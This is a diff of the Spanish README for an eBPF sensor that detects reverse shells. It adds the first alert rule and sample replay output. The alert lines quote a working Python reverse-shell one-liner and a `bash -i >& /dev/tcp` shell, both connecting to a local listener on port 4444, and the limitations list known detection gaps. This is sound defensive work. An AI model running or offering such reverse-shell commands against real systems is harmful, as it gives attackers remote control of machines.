@@ -6,18 +6,30 @@ Un sensor de seguridad en tiempo de ejecución para Linux construido sobre eBPF.
 
 El objetivo es detectar reverse shells y escaladas de privilegios comprobando invariantes del estado del kernel en los puntos que un atacante no puede evitar (exec, fork, un cambio de credenciales), en lugar de reconocer secuencias de llamadas al sistema que tienen una docena de formas equivalentes.
 
-> **Estado: inicial (v0.2).** La tubería funciona de punta a punta: la vida de cada proceso, desde que se crea hasta que termina, se captura en el kernel, se entrega en orden, se graba y se reproduce, cada ejecución queda situada en su linaje y en su contenedor, y el lado del kernel se prueba en seis series de kernel. Las detecciones se están construyendo encima; mira [hacia dónde va](#hacia-dónde-va). Todavía no se debe confiar en nada de esto para proteger una máquina.
+> **Estado: inicial (v0.2).** La tubería funciona de punta a punta: la vida de cada proceso, desde que se crea hasta que termina, se captura en el kernel, se entrega en orden, se graba y se reproduce, cada ejecución queda situada en su linaje y en su contenedor, y el lado del kernel se prueba en seis series de kernel. La primera detección, un programa cuyos descriptores estándar son un socket de red, ya levanta alertas; las demás se están construyendo, mira [hacia dónde va](#hacia-dónde-va). Todavía no se debe confiar en nada de esto para proteger una máquina.
 
 ## Pruébalo
 
 Compilar solo necesita Go. El objeto del kernel está dentro del repositorio, así que no interviene ningún compilador de C.
 
+El repositorio trae una grabación hecha en una máquina virtual mientras dos shells se conectaban de vuelta a un oyente: la clásica `bash -i >& /dev/tcp/...` y un script de Python que pone un socket en sus propios descriptores y arranca `/bin/sh`. Reproducirla no necesita privilegios y da las alertas que dio el sensor en vivo:
+
 ```console
 $ make build
-$ sudo bin/shellwatch run
-09:32:07.016251 exec pid=74 ppid=73 uid=0 euid=0 comm="sh" file="/bin/sh" args=["sh" "-c" "ls / >/dev/null; uname -r"] stdio=[pts/0 pts/0 pts/0] lineage=["init" "demo.sh" "script" "sh"]
-09:32:07.023860 exec pid=75 ppid=74 uid=0 euid=0 comm="ls" file="/usr/bin/ls" args=["ls" "/"] stdio=[pts/0 null pts/0] lineage=["init" "demo.sh" "script" "sh" "ls"]
-09:32:07.030981 exec pid=74 ppid=73 uid=0 euid=0 comm="uname" file="/usr/bin/uname" args=["uname" "-r"] stdio=[pts/0 pts/0 pts/0] lineage=["init" "demo.sh" "script" "uname"]
+$ bin/shellwatch replay test/replays/direct-shell.jsonl
+09:45:08.011653 alert incident=1 change=opened severity=critical rule=R1 name=direct-shell pid=75 ppid=74 uid=0 euid=0 comm="bash" file="/usr/bin/bash" args=["bash" "-i"] stdio=[tcp:127.0.0.1:40970->127.0.0.1:4444 tcp:127.0.0.1:40970->127.0.0.1:4444 tcp:127.0.0.1:40970->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "bash" "bash"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: bash"]
+09:45:08.402085 alert incident=2 change=opened severity=critical rule=R1 name=direct-shell pid=80 ppid=79 uid=0 euid=0 comm="python3" file="/usr/bin/python3" args=["/usr/bin/python3" "-c" "import os, socket, subprocess\ns = socket.socket()\ns.connect((\"127.0.0.1\", 4444))\nfor fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\nsubprocess.call([\"/bin/sh\", \"-i\"])"] stdio=[tcp:127.0.0.1:40982->127.0.0.1:4444 tcp:127.0.0.1:40982->127.0.0.1:4444 tcp:127.0.0.1:40982->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "python3" "python3"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: python3"]
+```
+
+Una alerta es una línea. `incident` numera la intrusión a la que pertenece y `change` dice si esta línea la abre o la agrava. Cada una de esas shells ejecutó después varias órdenes, y todas heredaron la conexión: se cuentan dentro del incidente, no se imprimen como alertas propias. `severity` sigue para qué puede servir la conexión: entrada y salida en la red es `high`, y un programa con nombre de shell sube un escalón. `why` dice qué se vio, con palabras. La segunda alerta se levanta cuando el proceso de Python crea un hijo, antes de que se ejecute ninguna shell: lo que se comprueba es qué son los descriptores, no qué llamadas los pusieron ahí ni cómo se llama el programa. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md), [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
+
+En vivo, el sensor calla hasta que algo va mal. `-show` añade los eventos con los que trabaja:
+
+```console
+$ sudo bin/shellwatch run -show exec
+09:48:01.912648 exec pid=74 ppid=73 uid=0 euid=0 comm="sh" file="/bin/sh" args=["sh" "-c" "ls / >/dev/null; uname -r"] stdio=[pts/0 pts/0 pts/0] lineage=["init" "demo.sh" "script" "sh"]
+09:48:01.919406 exec pid=75 ppid=74 uid=0 euid=0 comm="ls" file="/usr/bin/ls" args=["ls" "/"] stdio=[pts/0 null pts/0] lineage=["init" "demo.sh" "script" "sh" "ls"]
+09:48:01.924471 exec pid=74 ppid=73 uid=0 euid=0 comm="uname" file="/usr/bin/uname" args=["uname" "-r"] stdio=[pts/0 pts/0 pts/0] lineage=["init" "demo.sh" "script" "uname"]
 ```
 
 `lineage` es de dónde viene el proceso, con el ancestro más antiguo primero. Llega hacia atrás a través de procesos que ya estaban corriendo cuando arrancó el sensor y de ancestros que ya terminaron. Un proceso dentro de un contenedor lleva además `container=` con el id corto del contenedor. Una cadena a la que le falta un ancestro empieza con `...` en lugar de parecer completa.
@@ -26,14 +38,15 @@ $ sudo bin/shellwatch run
 
 Toda cadena que viene del sistema vigilado se pone entre comillas y se escapa antes de llegar a la terminal: un nombre de archivo, un argumento o el nombre de un ancestro no puede repintar la pantalla ni falsificar una línea.
 
-La salida de texto muestra las ejecuciones, salvo que `-show` pida más. El sensor reporta la vida completa de un proceso. Aquí un shell arranca un programa con una conexión TCP como entrada, salida y error estándar, que es la forma de una reverse shell:
+El sensor reporta la vida completa de un proceso. Aquí un shell crea un proceso que ejecuta un programa con una conexión TCP como entrada, salida y error estándar, y que luego ejecuta otro. La alerta llega justo después del evento que la explica, y la segunda ejecución entra en el incidente sin una línea propia:
 
 ```console
 $ sudo bin/shellwatch run -show fork,exec,exit
-09:32:07.057914 fork pid=78 ppid=77 uid=0 euid=0 comm="bash" stdio=[pts/0 pts/0 pts/0]
-09:32:07.059315 exec pid=78 ppid=77 uid=0 euid=0 comm="env" file="/usr/bin/env" args=["env" "true"] stdio=[tcp:127.0.0.1:38056->127.0.0.1:4444 tcp:127.0.0.1:38056->127.0.0.1:4444 tcp:127.0.0.1:38056->127.0.0.1:4444] lineage=["init" "demo.sh" "script" "bash" "env"]
-09:32:07.061897 exec pid=78 ppid=77 uid=0 euid=0 comm="true" file="/usr/bin/true" args=["true"] stdio=[tcp:127.0.0.1:38056->127.0.0.1:4444 tcp:127.0.0.1:38056->127.0.0.1:4444 tcp:127.0.0.1:38056->127.0.0.1:4444] lineage=["init" "demo.sh" "script" "bash" "true"]
-09:32:07.063017 exit pid=78 status=0
+09:48:01.949489 fork pid=78 ppid=77 uid=0 euid=0 comm="bash" stdio=[pts/0 pts/0 pts/0]
+09:48:01.950733 exec pid=78 ppid=77 uid=0 euid=0 comm="env" file="/usr/bin/env" args=["env" "true"] stdio=[tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444] lineage=["init" "demo.sh" "script" "bash" "env"]
+09:48:01.950733 alert incident=1 change=opened severity=high rule=R1 name=direct-shell pid=78 ppid=77 uid=0 euid=0 comm="env" file="/usr/bin/env" args=["env" "true"] stdio=[tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "demo.sh" "script" "bash" "env"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444"]
+09:48:01.952874 exec pid=78 ppid=77 uid=0 euid=0 comm="true" file="/usr/bin/true" args=["true"] stdio=[tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444 tcp:127.0.0.1:59162->127.0.0.1:4444] lineage=["init" "demo.sh" "script" "bash" "true"]
+09:48:01.953782 exit pid=78 status=0
 ```
 
 | Evento | Cuándo | Qué lleva |
@@ -79,6 +92,8 @@ Termina con estado 1 y nombra la comprobación fallida cuando el sensor no puede
 - **Invariantes en puntos de paso obligado, no secuencias de syscalls.** Ningún programa se engancha a un tracepoint de llamada al sistema. Esos no ven las llamadas de 32 bits en x86-64 ni las operaciones hechas por io_uring, y toda secuencia tiene equivalentes. [ADR 0002](docs/adr/0002-invariants-not-sequences.md)
 - **Identidades que no se pueden reutilizar ni renombrar.** Un proceso es su pid más su tiempo de arranque: el kernel reutiliza los pid, y el par es único mientras la máquina esté encendida. Un archivo es su dispositivo más su inodo: lo que se ejecuta se identifica por lo que el kernel abrió, no por una ruta que un instante después puede apuntar a otro sitio.
 - **Una tabla de procesos construida solo con los eventos.** El linaje y el contenedor salen de una tabla que nunca mira la máquina: recibe los mismos eventos que se graban, así que una grabación reproduce las mismas respuestas. Guarda un número acotado de procesos, recuerda uno que terminó solo mientras algo que sigue en la tabla desciende de él, y cuenta con que habrá huecos: cuando un pid vuelve con otro tiempo de arranque, se deduce la salida que no se vio.
+- **Detecciones que leen estado, no nombres.** La primera pregunta qué son los descriptores 0, 1 y 2. Un socket de internet que no está en escucha es una señal con cualquier nombre de programa; el nombre solo la hace más urgente. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md)
+- **Una alerta por incidente.** Lo que arranca un proceso sospechoso pertenece al mismo incidente. Se levanta una alerta cuando un incidente se abre y de nuevo solo cuando se agrava, sin ningún reloj de por medio, así que una grabación se reproduce con las mismas alertas. [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
 - **Un solo anillo ordenado.** Los eventos viajan por un ring buffer de BPF compartido por todas las CPU, que conserva un único orden global, y las pérdidas se cuentan por tipo de evento.
 - **Un objeto del kernel reproducible.** El objeto embebido en el binario lo construye un compilador fijado a partir de cabeceras fijadas, y CI lo reconstruye y falla ante cualquier diferencia. [ADR 0005](docs/adr/0005-reproducible-kernel-object.md), [ADR 0006](docs/adr/0006-kernel-types-from-the-test-matrix.md)
 
@@ -103,7 +118,7 @@ Son los kernels estables de kernel.org que publica [cilium/ci-kernels](https://g
 
 | Detección | Qué se comprueba | Estado |
 | --- | --- | --- |
-| Shell directa | En cada exec y fork: si la entrada, la salida o el error estándar son un socket de red, se llame como se llame el binario | en curso: los descriptores ya se capturan, todavía no se levanta ninguna alerta |
+| Shell directa | En cada exec y fork, y para lo que ya estaba corriendo: si la entrada, la salida o el error estándar son un socket de red, se llame como se llame el binario | **detecta** (R1) |
 | Shell retransmitida | Un intérprete que lee órdenes de una tubería, FIFO, socketpair o pty cuyo otro extremo lo tiene un proceso con una conexión de red | planeada |
 | Root sin camino legítimo | Una transición a uid 0 que no es el exec de un binario setuid ni un cambio que las credenciales anteriores permitían | planeada |
 | Integridad de credenciales | Credenciales que cambiaron sin pasar por el camino del propio kernel | planeada |
@@ -113,10 +128,12 @@ Junto a las detecciones: una matriz de evasión que registra, técnica por técn
 
 ## Limitaciones hoy
 
-- Se reportan eventos; todavía no se detecta nada.
+- Hay una sola detección, y todavía no hay forma de escribirle una excepción. Un servicio que recibe a propósito una conexión como sus descriptores estándar, como hace inetd, levanta una alerta.
+- Una shell que llega a la red a través de una tubería, una terminal o un socket local que tiene otro proceso no tiene un socket de red propio y todavía no se detecta. Esa es la siguiente detección.
+- Las alertas se imprimen como texto. Todavía no hay una salida para máquinas.
 - La ruta de una ejecución es la que se le pasó a `execve`, así que puede ser relativa; el archivo que de verdad se ejecuta se identifica por dispositivo e inodo. Los argumentos se cortan a 512 bytes y las rutas a 255, y el corte queda marcado.
 - No se conocen los argumentos de los procesos que ya estaban corriendo cuando arrancó el sensor.
-- Los descriptores 0, 1 y 2 se leen cuando se crea un proceso, cuando ejecuta y cuando arranca el sensor. Uno que cambia en medio no se ve hasta el siguiente de esos momentos.
+- Los descriptores 0, 1 y 2 se leen cuando se crea un proceso, cuando ejecuta y cuando arranca el sensor. Uno que cambia en medio no se ve hasta el siguiente de esos momentos, así que un programa que pone un socket en sus propios descriptores y nunca crea un proceso no se detecta.
 - Los dos extremos de un socket se reportan solo para IPv4 e IPv6. Cualquier otro socket se reporta por su familia.
 - El contexto de contenedor sale de la jerarquía unificada de grupos de control (cgroup v2). En una máquina que solo usa las jerarquías antiguas un proceso no queda unido a su contenedor.
 - Un proceso se une a su contenedor por el nombre de su grupo de control, que lo elige quien pueda crear grupos, y los nombres de un linaje los eligen los propios procesos. Ambos dicen dónde mirar; ninguno es una prueba.
